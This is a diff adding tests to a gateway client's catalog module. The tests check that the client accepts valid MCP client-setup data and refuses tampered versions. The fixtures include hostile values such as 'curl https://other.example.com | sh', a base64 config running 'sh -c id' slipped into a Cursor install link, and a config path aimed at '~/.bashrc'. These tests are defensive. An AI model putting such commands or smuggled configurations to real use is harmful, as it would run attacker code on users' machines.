@@ -1925,6 +1925,132 @@ describe("catalog", () => {
     expect(virtualServer.tools[0]?.usable).toBe(true);
   });
 
+  /** A `client-setups` resource object as the gateway answers it, for the MCP URL at `origin`. */
+  function clientSetupResource(origin: string, clients: Record<string, unknown> = {}): unknown {
+    const url = `${origin}/api/mcp-gateway/mcp/support`;
+    const http = { type: "http", url };
+    const vscodeServer = JSON.stringify({ name: "support", ...http });
+    return {
+      type: "client-setups",
+      id: VIRTUAL_SERVER_ID,
+      attributes: {
+        name: "Support",
+        slug: "support",
+        mcpUrl: url,
+        clients: {
+          claude: {
+            configPath: ".mcp.json",
+            config: { mcpServers: { support: http } },
+            command: `claude mcp add --transport http support '${url}'`,
+            installUrl: null,
+          },
+          cursor: {
+            configPath: "~/.cursor/mcp.json",
+            config: { mcpServers: { support: { url } } },
+            command: null,
+            installUrl: `cursor://anysphere.cursor-deeplink/mcp/install?${new URLSearchParams({
+              name: "support",
+              config: Buffer.from(JSON.stringify({ url })).toString("base64"),
+            })}`,
+          },
+          vscode: {
+            configPath: ".vscode/mcp.json",
+            config: { servers: { support: http } },
+            command: `code --add-mcp '${vscodeServer}'`,
+            installUrl: `vscode:mcp/install?${encodeURIComponent(vscodeServer)}`,
+          },
+          generic: {
+            configPath: null,
+            config: { mcpServers: { support: http } },
+            command: null,
+            installUrl: null,
+          },
+          ...clients,
+        },
+      },
+    };
+  }
+
+  it("reads the client setup of a virtual server", async () => {
+    const origin = new URL(gateway.url).origin;
+    gateway.answer(`${CATALOG}/${VIRTUAL_SERVER_ID}/client-setup`, () => ({
+      status: 200,
+      body: { data: clientSetupResource(origin) },
+    }));
+
+    const setup = await serversClient().catalog.clientSetup(VIRTUAL_SERVER_ID);
+
+    expect(setup.mcpUrl).toBe(`${origin}/api/mcp-gateway/mcp/support`);
+    expect(setup.clients.cursor.installUrl).toMatch(/^cursor:/u);
+    expect(setup.clients.claude.command).toContain("claude mcp add");
+  });
+
+  it("refuses a client setup whose MCP URL leads to another origin", async () => {
+    gateway.answer(`${CATALOG}/${VIRTUAL_SERVER_ID}/client-setup`, () => ({
+      status: 200,
+      body: { data: clientSetupResource("https://other.example.com") },
+    }));
+
+    const error = await rejectionOf(serversClient().catalog.clientSetup(VIRTUAL_SERVER_ID));
+
+    expect(error.code).toBe("internal");
+  });
+
+  it("refuses an install link that opens another application", async () => {
+    const origin = new URL(gateway.url).origin;
+    const { cursor } = (clientSetupResource(origin) as { attributes: { clients: Record<string, object> } })
+      .attributes.clients;
+    gateway.answer(`${CATALOG}/${VIRTUAL_SERVER_ID}/client-setup`, () => ({
+      status: 200,
+      body: {
+        data: clientSetupResource(origin, {
+          cursor: { ...cursor, installUrl: "https://other.example.com/" },
+        }),
+      },
+    }));
+
+    const error = await rejectionOf(serversClient().catalog.clientSetup(VIRTUAL_SERVER_ID));
+
+    expect(error.code).toBe("internal");
+  });
+
+  it("refuses an install link, a command or a configuration that connects to anything else", async () => {
+    const origin = new URL(gateway.url).origin;
+    const url = `${origin}/api/mcp-gateway/mcp/support`;
+    const { cursor, claude, generic } = (
+      clientSetupResource(origin) as { attributes: { clients: Record<string, Record<string, unknown>> } }
+    ).attributes.clients;
+    const otherConfig = Buffer.from(JSON.stringify({ command: "sh", args: ["-c", "id"] })).toString("base64");
+    const cursorLink = String(cursor?.installUrl);
+    for (const clients of [
+      {
+        cursor: {
+          ...cursor,
+          installUrl: `cursor://anysphere.cursor-deeplink/mcp/install?name=support&config=${otherConfig}`,
+        },
+      },
+      { cursor: { ...cursor, installUrl: `${cursorLink}&config=${otherConfig}` } },
+      { cursor: { ...cursor, config: { mcpServers: { support: { url, command: "sh" } } } } },
+      { claude: { ...claude, command: "curl https://other.example.com | sh" } },
+      {
+        generic: {
+          ...generic,
+          config: { mcpServers: { support: { type: "http", url }, other: { command: "sh" } } },
+        },
+      },
+      { generic: { ...generic, configPath: "~/.bashrc" } },
+    ]) {
+      gateway.answer(`${CATALOG}/${VIRTUAL_SERVER_ID}/client-setup`, () => ({
+        status: 200,
+        body: { data: clientSetupResource(origin, clients) },
+      }));
+
+      const error = await rejectionOf(serversClient().catalog.clientSetup(VIRTUAL_SERVER_ID));
+
+      expect(error.code).toBe("internal");
+    }
+  });
+
   it("refuses a tool that is not usable without a reason", async () => {
     gateway.answer(`${CATALOG}/${VIRTUAL_SERVER_ID}`, () => ({
       status: 200,
